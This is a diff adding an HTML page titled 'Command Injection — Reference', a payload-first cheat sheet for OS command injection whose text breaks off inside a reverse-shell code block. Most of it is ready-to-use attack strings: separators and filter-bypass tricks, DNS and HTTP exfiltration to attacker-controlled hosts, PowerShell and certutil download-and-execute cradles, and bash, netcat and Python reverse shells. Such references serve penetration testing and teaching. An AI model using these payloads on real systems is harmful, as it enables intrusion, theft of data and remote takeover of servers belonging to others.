@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Command Injection — Reference</title>
+<style>
+:root{
+  --bg:#0a0c14; --panel:#11131f; --panel2:#0d0f1a; --code:#07080f;
+  --border:#232739; --text:#c9cde0; --muted:#7e84a0; --soft:#9ea4c2;
+  --accent:#a378ff; --accent-d:#7b4fd8; --amber:#e0a54a; --blue:#6cb6ff;
+  --active:#1c1533; --sidebar:272px;
+}
+body.light{
+  --bg:#f6f5fb; --panel:#ffffff; --panel2:#efecf8; --code:#f3f1fb;
+  --border:#ddd7ea; --text:#1c1830; --muted:#5b5775; --soft:#39354f;
+  --accent:#6d28d9; --accent-d:#6d28d9; --amber:#b5771a; --blue:#1769c0;
+  --active:#ece3fb;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:var(--active);color:var(--accent);border-left-color:var(--accent)}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.c-cmt{color:var(--muted)}
+.c-hi{color:var(--accent);font-weight:700}
+.c-ok{color:var(--amber);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#120a24;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Cmd<span>i</span></div>
+  <span class="tag">OS command injection → RCE · payloads</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Command Injection — Reference</h1>
+    <div class="sub">Separators · blind channels · filter bypass · RCE → reverse shell</div>
+    <div class="meta">Aleix Pascual · 2026-11-22</div>
+  </div>
+  <div id="content">
+<p>A practical, payload-first reference for <strong>OS command injection</strong>: getting your input into a shell
+call, chaining commands, confirming execution when nothing comes back (time, file, out-of-band), beating
+the filters that block separators and keywords, and turning a single command into an interactive shell.
+Use only on systems you are authorized to test.</p>
+
+<h1 id="workflow">Workflow</h1>
+<p>Every command injection follows the same spine; only the channel and the filter bypass change:</p>
+<ol>
+<li><strong>Find the sink</strong>: any input that could reach the OS (a ping tool, a DNS lookup, a converter, a filename passed to a utility). Fuzz the usual parameter names.</li>
+<li><strong>Inject</strong> a separator plus a command whose effect you can observe.</li>
+<li><strong>Pick the channel</strong> by what comes back (see the table).</li>
+<li><strong>Beat the filter</strong> if the raw separator or keyword is blocked.</li>
+<li><strong>Confirm context</strong> (<code>id</code> / <code>whoami</code>), then escalate to a reverse shell and stabilize it.</li>
+</ol>
+<p>Blind command injection is really a <strong>channel problem</strong>: the command runs, but the output doesn't
+reach you through the HTTP response. Switch channel instead of giving up.</p>
+<table>
+<thead><tr><th>Channel</th><th>When it works</th><th>Probe</th></tr></thead>
+<tbody>
+<tr><td>In-band</td><td>Output is reflected in the response</td><td><code>; id</code></td></tr>
+<tr><td>Time-based</td><td>No output, but the command runs</td><td><code>&amp; ping -c 10 127.0.0.1 &amp;</code> / <code>&amp; sleep 5 &amp;</code></td></tr>
+<tr><td>File redirect</td><td>No output, but a dir is web-served or LFI-readable</td><td><code>&amp; whoami &gt; /var/www/static/x.txt &amp;</code></td></tr>
+<tr><td>Out-of-band</td><td>No output, but outbound DNS/HTTP is allowed</td><td><code>&amp; nslookup &lt;id&gt;.oob.net &amp;</code></td></tr>
+</tbody>
+</table>
+
+<h1 id="what-and-where">What it is &amp; where it appears</h1>
+<p>Command injection (a.k.a. shell injection) happens when the app passes unsanitised input to a call that
+hands it to the operating-system shell. The result runs with the app's privileges. The sink is almost always
+one of these:</p>
+<table>
+<thead><tr><th>Stack</th><th>Dangerous sinks</th></tr></thead>
+<tbody>
+<tr><td>PHP</td><td><code>system</code> <code>exec</code> <code>shell_exec</code> <code>passthru</code> <code>popen</code> <code>proc_open</code> backticks</td></tr>
+<tr><td>Python</td><td><code>os.system</code> <code>os.popen</code> <code>subprocess.*(shell=True)</code></td></tr>
+<tr><td>Node.js</td><td><code>child_process.exec</code> / <code>execSync</code> (spawn a shell), <code>eval</code>, <code>new Function</code></td></tr>
+<tr><td>Java</td><td><code>Runtime.getRuntime().exec</code>, <code>ProcessBuilder</code> with a shell string</td></tr>
+<tr><td>Ruby / Perl</td><td>backticks, <code>system</code>, <code>open("| ...")</code>, <code>eval</code></td></tr>
+</tbody>
+</table>
+<p>The feature on top is usually something that legitimately shells out: <strong>ping / nslookup / whois /
+traceroute</strong>, image or <strong>PDF converters</strong>, <code>tar</code>/<code>zip</code>, antivirus scans, mail sending, or a
+filename handed to a command-line tool. Parameter names worth fuzzing:</p>
+<pre><code>cmd  exec  command  execute  ping  query  jump  code  reg  do  func
+arg  option  load  process  step  read  function  req  feature  exe
+module  payload  run  print  host  ip  dns  domain  url  file  name</code></pre>
+<blockquote>
+<p><strong>Second-order.</strong> Your input isn't always executed where you submit it. A value stored now
+(a hostname, a filename, a log field) may be fed to a shell later by a cron job, a report generator or a
+log parser. If the immediate response is clean, consider whether the data lands in something that processes
+it out-of-band — and watch your OOB listener for a delayed hit.</p>
+</blockquote>
+
+<h1 id="confirm">Confirm the injection</h1>
+<p>First prove the command runs. A unique string echoed back is unambiguous; then fingerprint the OS.</p>
+<pre><code><span class="c-cmt"># Canary -- the trailing &amp; keeps the rest of the original command from breaking yours</span>
+&amp; echo aiwefwlguh &amp;
+<span class="c-cmt"># If "aiwefwlguh" appears in the response, you have in-band execution.</span></code></pre>
+<table>
+<thead><tr><th>Purpose</th><th>Linux</th><th>Windows</th></tr></thead>
+<tbody>
+<tr><td>Current user</td><td><code>whoami</code> / <code>id</code></td><td><code>whoami</code></td></tr>
+<tr><td>OS / version</td><td><code>uname -a</code></td><td><code>ver</code> / <code>systeminfo</code></td></tr>
+<tr><td>Network config</td><td><code>ifconfig</code> / <code>ip a</code></td><td><code>ipconfig /all</code></td></tr>
+<tr><td>Connections</td><td><code>netstat -an</code></td><td><code>netstat -an</code></td></tr>
+<tr><td>Processes</td><td><code>ps -ef</code></td><td><code>tasklist</code></td></tr>
+</tbody>
+</table>
+
+<h1 id="separators">Separators &amp; chaining operators</h1>
+<p>The separator is what detaches your command from the one the app was building. Which ones work depends on
+the OS and on how the shell parses metacharacters.</p>
+<pre><code><span class="c-cmt"># Work on BOTH Windows and Unix</span>
+&amp;          <span class="c-cmt"># run both; cmd1 backgrounded (second command's output shows)</span>
+&amp;&amp;         <span class="c-cmt"># run cmd2 only if cmd1 succeeds</span>
+|          <span class="c-cmt"># pipe cmd1 output into cmd2</span>
+||         <span class="c-cmt"># run cmd2 only if cmd1 fails</span>
+
+<span class="c-cmt"># Unix only</span>
+;          <span class="c-cmt"># sequential</span>
+%0a        <span class="c-cmt"># newline (0x0a / \n) -- also a great filter bypass</span>
+
+<span class="c-cmt"># Inline substitution (Unix only) -- runs inside the original command</span>
+`id`
+$(id)</code></pre>
+<p>Example: a stock checker runs <code>stockreport.pl 381 29</code>. Injecting <code>381 &amp; whoami &amp;</code> into the first
+field turns it into <code>stockreport.pl 381 &amp; whoami &amp; 29</code> and your <code>whoami</code> runs.</p>
+<blockquote>
+<p><strong>Inside quotes?</strong> If your input is placed within a quoted string in the original command, close
+the quote first (<code>"</code> or <code>'</code>) before the separator, e.g. <code>"; id ;"</code>. Unsure which shell you're in?
+A URL-encoded newline <code>%0a</code> often fires where <code>;</code> and <code>|</code> are filtered.</p>
+</blockquote>
+<h2 id="url-encoding">URL-encoding the operators</h2>
+<p>Input arrives over HTTP, so the server URL-decodes it before it reaches the shell. Encode the separator to
+slip past a filter that only inspects the raw string — and <strong>double-encode</strong> it when a WAF decodes once
+before checking but the app decodes again.</p>
+<table>
+<thead><tr><th>Operator</th><th>Char</th><th>URL-encoded</th><th>Double-encoded</th><th>What runs</th></tr></thead>
+<tbody>
+<tr><td>Semicolon</td><td><code>;</code></td><td><code>%3b</code></td><td><code>%253b</code></td><td>Both (Unix)</td></tr>
+<tr><td>Newline</td><td><code>\n</code></td><td><code>%0a</code></td><td><code>%250a</code></td><td>Both (Unix) — CRLF: <code>%0d%0a</code></td></tr>
+<tr><td>Background</td><td><code>&amp;</code></td><td><code>%26</code></td><td><code>%2526</code></td><td>Both — 2nd shown first</td></tr>
+<tr><td>Pipe</td><td><code>|</code></td><td><code>%7c</code></td><td><code>%257c</code></td><td>Both — 2nd output only</td></tr>
+<tr><td>AND</td><td><code>&amp;&amp;</code></td><td><code>%26%26</code></td><td><code>%2526%2526</code></td><td>2nd if 1st succeeds</td></tr>
+<tr><td>OR</td><td><code>||</code></td><td><code>%7c%7c</code></td><td><code>%257c%257c</code></td><td>2nd if 1st fails</td></tr>
+<tr><td>Backticks</td><td><code>``</code></td><td><code>%60%60</code></td><td><code>%2560%2560</code></td><td>Inline (Unix)</td></tr>
+<tr><td>Subshell</td><td><code>$()</code></td><td><code>%24%28%29</code></td><td><code>%2524%2528%2529</code></td><td>Inline (Unix)</td></tr>
+</tbody>
+</table>
+<p>Other characters you'll often need to encode, plus the space variants:</p>
+<table>
+<thead><tr><th>Char</th><th>Encoded</th><th>Use</th></tr></thead>
+<tbody>
+<tr><td>space</td><td><code>%20</code> · <code>+</code> · <code>%09</code> (tab)</td><td>argument separation (or <code>${IFS}</code>)</td></tr>
+<tr><td><code>&lt;</code> <code>&gt;</code></td><td><code>%3c</code> <code>%3e</code></td><td>redirection / file descriptors</td></tr>
+<tr><td><code>'</code> <code>"</code></td><td><code>%27</code> <code>%22</code></td><td>close a quoted context</td></tr>
+<tr><td><code>#</code></td><td><code>%23</code></td><td>comment out the trailing args</td></tr>
+<tr><td><code>/</code> <code>.</code></td><td><code>%2f</code> <code>%2e</code></td><td>paths — overlong UTF-8 <code>%c0%af</code> / <code>%c0%ae</code> dodges some WAFs</td></tr>
+<tr><td><code>\</code></td><td><code>%5c</code></td><td>escape / split a blocked word</td></tr>
+</tbody>
+</table>
+
+<h1 id="argument-injection">Command vs argument injection</h1>
+<p>When the app builds an argument array instead of a shell string (<code>subprocess.run([...])</code>,
+<code>execFile</code>, <code>ProcessBuilder</code> with a list), the separators above do nothing — there's no shell to
+interpret them. But you often still control an <strong>argument</strong>, and many binaries have argument sinks of
+their own.</p>
+<pre><code><span class="c-cmt"># You can only append/alter arguments to a fixed command:</span>
+curl http://attacker.tld/ -o webshell.php      <span class="c-cmt"># write a file via -o</span>
+ssh '-oProxyCommand="touch /tmp/foo"' x@x       <span class="c-cmt"># ssh runs the proxy command</span>
+psql -o'|id &gt; /tmp/foo'                          <span class="c-cmt"># output to a command</span>
+tar -cf x.tar --checkpoint=1 --checkpoint-action=exec=id .
+find . -exec id ;
+chrome '--gpu-launcher="id &gt; /tmp/foo"'</code></pre>
+<ul>
+<li><strong>Diagnose</strong> it by flipping behaviour with a harmless flag (<code>--help</code>, <code>--version</code>): if the response changes, you control arguments.</li>
+<li><strong>End option parsing</strong> with <code>--</code> so what follows is treated as a positional argument, not a flag.</li>
+</ul>
+<blockquote>
+<p><strong>WorstFit (Windows Best-Fit).</strong> On Windows, ANSI "best-fit" character mapping converts some
+Unicode characters to ASCII at the API boundary. A fullwidth quote <code>＂</code> (U+FF02) can become a real
+<code>"</code> after a filter that only blocked the ASCII quote already ran — reopening argument injection on a
+"sanitised" input: <code>＂ --use-askpass=calc ＂</code>.</p>
+</blockquote>
+
+<h1 id="blind-time">Blind — time-based</h1>
+<p>No output in the response? Make the server wait and measure it. A consistent delay that tracks your sleep
+value confirms execution.</p>
+<pre><code><span class="c-cmt"># Linux</span>
+&amp; ping -c 10 127.0.0.1 &amp;        <span class="c-cmt"># ~10s on the loopback</span>
+&amp; sleep 5 &amp;
+x || sleep 5 ||                 <span class="c-cmt"># works regardless of the first command's exit</span>
+
+<span class="c-cmt"># Windows</span>
+&amp; ping -n 10 127.0.0.1 &amp;
+&amp; timeout /t 10 &amp;
+
+<span class="c-cmt"># Exfiltrate one character at a time by conditional delay</span>
+if [ $(whoami|cut -c 1) == s ]; then sleep 5; fi   <span class="c-ok"># 5s = guess correct</span>
+if [ $(whoami|cut -c 1) == a ]; then sleep 5; fi   <span class="c-cmt"># instant = wrong</span></code></pre>
+<blockquote>
+<p>Time is noisy. Account for <strong>rate limiting, caches, queues and network jitter</strong>: repeat each
+measurement, use a delay long enough to stand out from baseline, and test a couple of values before trusting
+the signal.</p>
+</blockquote>
+
+<h1 id="blind-redirect">Blind — output redirection</h1>
+<p>If a directory on the box is reachable over HTTP (or through a separate LFI), redirect your command's
+output to a file there and read it back.</p>
+<pre><code><span class="c-cmt"># Write output into the web root, then fetch it in the browser</span>
+&amp; whoami &gt; /var/www/static/out.txt &amp;
+<span class="c-cmt">#   ->  GET https://target/out.txt</span>
+
+<span class="c-cmt"># Dir is writable but NOT directly served? Read the file through an LFI</span>
+&amp; whoami &gt; /var/www/images/out.txt &amp;
+<span class="c-cmt">#   ->  GET /image?filename=out.txt   (the image endpoint reads /var/www/images)</span></code></pre>
+
+<h1 id="blind-oob">Blind — out-of-band &amp; DNS exfil</h1>
+<p>When the box can reach the internet, force a DNS or HTTP callback to a server you control. The lookup alone
+confirms execution; put command output in the subdomain to exfiltrate it.</p>
+<pre><code><span class="c-cmt"># Detection -- any of these</span>
+&amp; nslookup &lt;id&gt;.oob.attacker.net &amp;
+&amp; dig  &lt;id&gt;.oob.attacker.net &amp;
+&amp; curl http://&lt;id&gt;.oob.attacker.net/ &amp;
+&amp; wget http://&lt;id&gt;.oob.attacker.net/ &amp;
+
+<span class="c-cmt"># Exfil output in the subdomain label</span>
+&amp; nslookup `whoami`.&lt;id&gt;.oob.attacker.net &amp;
+for i in $(ls /); do host "$i.&lt;id&gt;.oob.attacker.net"; done</code></pre>
+<h2 id="dns-exfil-right">Doing DNS exfil properly</h2>
+<ul>
+<li><strong>Label limits:</strong> each DNS label is ≤ 63 chars, the whole name ≤ 253. Chunk long output.</li>
+<li><strong>Encode:</strong> raw output breaks DNS (spaces, <code>/</code>, dots). Hex or base32 it so every char is a valid label character — <code>whoami | xxd -p</code> or <code>| base32</code>.</li>
+<li><strong>Unique canary</strong> per request so you can match an interaction to the command that caused it.</li>
+<li><strong>Mind the noise</strong>: resolver caches, egress filtering, split-horizon/internal DNS and proxies all produce ambiguous signals. Confirm with a fixed name first, then send a non-sensitive lab value.</li>
+</ul>
+<p>Listeners: Burp Collaborator, <code>interactsh</code> (projectdiscovery), or a public logger like dnsbin.</p>
+
+<h1 id="filter-bypass">Filter bypass</h1>
+<p>Filters usually block a handful of characters or keywords. Each class has a standard way around it; real
+filters often need two or three combined.</p>
+<h2 id="bypass-space">Spaces blocked</h2>
+<pre><code>cat${IFS}/etc/passwd           <span class="c-cmt"># ${IFS} = internal field separator (space/tab)</span>
+{cat,/etc/passwd}              <span class="c-cmt"># brace expansion, comma instead of space</span>
+cat&lt;/etc/passwd                <span class="c-cmt"># redirection as a word separator</span>
+cat$IFS$9/etc/passwd
+X=$'cat\x20/etc/passwd'&amp;&amp;$X   <span class="c-cmt"># build the spaced command in a var</span>
+;ls%09-al%09/home              <span class="c-cmt"># %09 = tab</span></code></pre>
+<h2 id="bypass-words">Blacklisted keywords</h2>
+<pre><code><span class="c-cmt"># Break the word so a string match misses it, but the shell still resolves it</span>
+w'h'o'am'i        wh''oami        'w'hoami        <span class="c-cmt"># quotes</span>
+w"h"o"am"i        "wh"oami                        <span class="c-cmt"># double quotes</span>
+w\ho\am\i         /\b\i\n/////s\h                 <span class="c-cmt"># backslashes</span>
+who$@ami          who$()ami       who$(echo am)i   <span class="c-cmt"># empty expansions</span>
+wh`echo `oami                                      <span class="c-cmt"># empty backtick</span></code></pre>
+<h2 id="bypass-slash">No slash / building paths</h2>
+<pre><code>cat ${HOME:0:1}etc${HOME:0:1}passwd     <span class="c-cmt"># ${HOME:0:1} = "/"</span>
+/???/??t /???/p??s??                    <span class="c-cmt"># wildcards resolve to real paths</span>
+/bin/c?t /etc/p?ss??
+cat $(echo . | tr '!-0' '"-1')etc$(echo . | tr '!-0' '"-1')passwd</code></pre>
+<h2 id="bypass-encoding">Encoding</h2>
+<pre><code><span class="c-cmt"># Hex -- decode at runtime so the plaintext never appears in the request</span>
+cat `echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64"`
+cat `xxd -r -p &lt;&lt;&lt; 2f6574632f706173737764`
+abc=$'\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64';cat $abc
+
+<span class="c-cmt"># Base64 the whole payload past a keyword filter</span>
+echo d2hvYW1p | base64 -d | sh</code></pre>
+<h2 id="bypass-windows">Windows / random case</h2>
+<pre><code>wHoAmi                               <span class="c-cmt"># cmd/powershell are case-insensitive</span>
+@^p^o^w^e^r^shell                    <span class="c-cmt"># caret escapes characters in cmd</span>
+powershell C:\*\*32\c*?c.e?e         <span class="c-cmt"># wildcards -> calc.exe</span>
+ping%CommonProgramFiles:~10,-18%127.0.0.1   <span class="c-cmt"># env-var substring yields a char</span></code></pre>
+<h2 id="bypass-words-paths">Blacklisted commands &amp; paths</h2>
+<pre><code>/usr/bin/p?ng 127.0.0.1        <span class="c-cmt"># ? matches one char -> ping (glob dodges the word filter)</span>
+nma? -p 80 localhost          <span class="c-cmt"># -> nmap</span>
+cat$u /etc$u/passwd$u         <span class="c-cmt"># $u is undefined -> expands to nothing, hides the word</span>
+p${u}i${u}n${u}g              <span class="c-cmt"># -> ping, split so a string match misses it</span>
+!-1                           <span class="c-cmt"># history: re-runs the previous command</span>
+mi;whoa;!-1!-2                <span class="c-cmt"># !-1!-2 joins the last two tokens -> whoami</span></code></pre>
+<h2 id="bypass-pipes">Pipe blocked</h2>
+<pre><code><span class="c-cmt"># here-string (&lt;&lt;&lt;) instead of a literal | , payload base64'd</span>
+bash&lt;&lt;&lt;$(base64 -d&lt;&lt;&lt;Y2F0IC9ldGMvcGFzc3dkIHwgZ3JlcCAzMw==)</code></pre>
+<h2 id="bypass-envchars">Characters from env variables</h2>
+<pre><code>${PATH:0:1}        <span class="c-cmt"># -> /</span>
+${LS_COLORS:10:1}  <span class="c-cmt"># -> ; (in common environments)</span>
+${IFS}             <span class="c-cmt"># -> space/tab</span>
+<span class="c-cmt"># no slash AND no space in the payload itself:</span>
+cat${IFS}${PATH:0:1}etc${PATH:0:1}passwd</code></pre>
+<h2 id="bypass-ip">Obfuscate the target IP</h2>
+<pre><code><span class="c-cmt"># sink is ping/host/curl and 127.0.0.1 is filtered -> same address, other notations</span>
+127.1      2130706433      0x7f000001      0177.0.0.1</code></pre>
+<h2 id="bypass-regex">Allowlist regex + newline</h2>
+<pre><code><span class="c-cmt"># a regex that "only allows letters/numbers" but isn't anchored / ignores \n</span>
+127.0.0.1%0a id          <span class="c-cmt"># the newline starts a command the regex never checked</span></code></pre>
+<blockquote>
+<p><strong>Encode around validate-before-decode.</strong> If the filter checks the raw input but the app decodes
+it afterwards, URL-encoding the separator (<code>%3B</code> <code>%0a</code> <code>%26</code>) or using overlong UTF-8
+(<code>%c0%ae</code>) slips past the check. Combine with the tricks above when one alone isn't enough.</p>
+</blockquote>
+
+<h1 id="fuzzing">Fuzzing the injection</h1>
+<p>When you can't eyeball which separator or keyword survives the filter, let a wordlist map it — same idea as
+fuzzing upload extensions.</p>
+<pre><code><span class="c-cmt"># SecLists payloads worth loading</span>
+Fuzzing/command-injection-commix.txt
+Injections/command-injection.txt
+Fuzzing/special-chars.txt            <span class="c-cmt"># which separators pass at all</span>
+
+<span class="c-cmt"># ffuf -- FUZZ in the parameter, match on a reflected marker or on response time</span>
+ffuf -u 'http://target/ping?host=127.0.0.1FUZZ' -w command-injection.txt \
+     -mr 'root:' -fr 'invalid|blocked'
+
+<span class="c-cmt"># Time-based: sort by response duration to catch blind hits</span>
+ffuf -u 'http://target/ping?host=FUZZ' -w special-chars.txt -o out.json
+<span class="c-cmt"># then review the slowest responses (a sleep payload stands out)</span></code></pre>
+<p>In <strong>Burp Intruder</strong>: one Sniper position on the parameter, load the same list, then sort by status /
+length / <em>response received</em> time — the outlier is the payload that slipped through.</p>
+
+<h1 id="windows">Windows targets</h1>
+<p>Most of the catalogue above is Linux. On a Windows/IIS box the separators <code>&amp;</code> <code>&amp;&amp;</code> <code>|</code>
+<code>||</code> still work (and <code>%0a</code> sometimes), but the commands and the delivery differ.</p>
+<pre><code><span class="c-cmt"># Recon / time-based</span>
+whoami  &amp;  systeminfo  &amp;  ipconfig /all  &amp;  tasklist
+&amp; ping -n 10 127.0.0.1 &amp;          <span class="c-cmt"># time delay (-n count)</span>
+&amp; timeout /t 10 &amp;
+
+<span class="c-cmt"># PowerShell download cradle (in-memory, nothing written to disk)</span>
+powershell -nop -w hidden -c "IEX(IWR http://IP/s.ps1 -UseBasicParsing)"
+powershell -nop -enc &lt;base64-UTF16LE&gt;        <span class="c-cmt"># encoded command, dodges quote/space filters</span></code></pre>
+<p>When you'd rather stage a binary, split it into two requests — <strong>download first, execute second</strong>:</p>
+<pre><code><span class="c-cmt"># Request 1 -- certutil pulls the tool to a temp path</span>
+certutil -urlcache -split -f http://IP/nc.exe %TEMP%\nc.exe
+<span class="c-cmt"># Request 2 -- run it (listener: nc -lvnp 443 on your box)</span>
+%TEMP%\nc.exe IP 443 -e cmd.exe</code></pre>
+
+<h1 id="nodejs">Node.js</h1>
+<p>Two flavours. If the app concatenates input into <code>child_process.exec()</code> (which spawns
+<code>/bin/sh -c</code>), it's classic shell injection — the Unix separators apply. If input reaches
+<code>eval</code>/<code>new Function</code>/<code>vm</code>, you're injecting <em>JavaScript</em> into the process.</p>
+<pre><code><span class="c-cmt"># Is it evaluating JS? Probe with things only a JS engine returns</span>
+7*7            <span class="c-cmt"># -> 49  (if it echoes "7*7", it isn't evaluating)</span>
+7*'7'          <span class="c-cmt"># -> 49  (JS type coercion)</span>
+process.version
+typeof require <span class="c-cmt"># -> "function"</span>
+
+<span class="c-cmt"># Confirm code execution from a JS context</span>
+require('child_process').execSync('id').toString()</code></pre>
+<p>The fix is <code>execFile</code>/<code>spawn</code> without <code>shell</code>, passing each argument as its own array element —
+worth knowing so you can spot when it's <em>not</em> done. Real-world: Synology Photos ≤ 1.7.0-0794 reached an
+<code>exec()</code> call from unauthenticated WebSocket input.</p>
+
+<h1 id="php">PHP &amp; disable_functions</h1>
+<p>When output is reflected, confirming is immediate (<code>id</code> / <code>whoami</code>). The common roadblock is
+<code>disable_functions</code> in <code>php.ini</code> — a blacklist that removes <code>exec</code>, <code>system</code>,
+<code>shell_exec</code>, <code>passthru</code>, <code>popen</code>, <code>proc_open</code> from the function table.</p>
+<pre><code><span class="c-cmt"># Check what's actually disabled before assuming you're stuck</span>
+phpinfo();
+ini_get('disable_functions');
+function_exists('exec');</code></pre>
+<p>The go-to tool is <a href="https://github.com/TarlogicSecurity/Chankro">Chankro</a> (Tarlogic): give it your
+binary or command plus a writable path and it builds a <code>.so</code> and a PHP loader that abuse
+<code>putenv()</code> + <code>mail()</code> to force an <code>LD_PRELOAD</code>, running your code straight past
+<code>disable_functions</code> <em>and</em> <code>open_basedir</code>. To first see <em>which</em> technique is even open
+given what's disabled, feed the list to <a href="https://github.com/teambi0s/dfunc-bypasser">dfunc-bypasser</a>.</p>
+<p>Because it's a blacklist, it leaks. Common escapes when the obvious sinks are gone:</p>
+<ul>
+<li><strong>LD_PRELOAD</strong> via <code>putenv()</code> + <code>mail()</code>/<code>error_log()</code> — the trick Chankro automates.</li>
+<li><strong>FFI</strong> (Foreign Function Interface) if the extension is loaded.</li>
+<li><strong>Apache <code>mod_cgi</code></strong>, or a <strong>COM object</strong> on Windows/IIS.</li>
+<li>A less-common sink the blacklist forgot (<code>imap_open</code>, <code>proc_open</code>, <code>pcntl_exec</code>).</li>
+</ul>
+
+<h1 id="commix">Commix</h1>
+<p>Automates detection and exploitation of command injection (classic, time-based, file-based, eval-based).
+Good for confirming and for grabbing a shell once you've found the point manually.</p>
+<pre><code>commix --url="http://target/x?host=127.0.0.1" --os-cmd=whoami
+commix --url="http://target/x" --data="host=127.0.0.1" --os-shell
+commix -r request.txt --os-shell        <span class="c-cmt"># feed a saved Burp request</span></code></pre>
+
+<h1 id="reverse-shell">Reverse shell &amp; stabilization</h1>
+<p>Check the identity and context first — RCE as <code>www-data</code> in a container is not root on the host. Then
+trade the single-command channel for an interactive shell: start a listener (<code>nc -lvnp 443</code>) and fire
+one payload as your command.</p>
+<pre><code><span class="c-cmt"># Linux -- pick one the target can run</span>
+bash -i &gt;&amp; /dev/tcp/IP/443 0&gt;&amp;1
+nc -e /bin/sh IP 443
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc IP 443 &gt;/tmp/f   <span class="c-cmt"># nc without -e</span>
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("IP",443));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")'
+
+<span class="c-cmt"># When inline payloads are filtered, fetch and run a script instead</span>
+wget http://IP/r.sh -O /tmp/r.sh; sh /tmp/r.sh</code></pre>
+<h2 id="revsh-filtered">Reverse shells past heavy filters</h2>
+<pre><code><span class="c-cmt"># Double-base64 -- dodges bad chars like + ; ${IFS} replaces spaces</span>
+cmd='bash -i &gt;&amp; /dev/tcp/IP/443 0&gt;&amp;1'
+echo "$cmd" | base64 | base64            <span class="c-cmt"># -> BLOB</span>
+echo${IFS}BLOB|base64${IFS}-d|base64${IFS}-d|bash
+
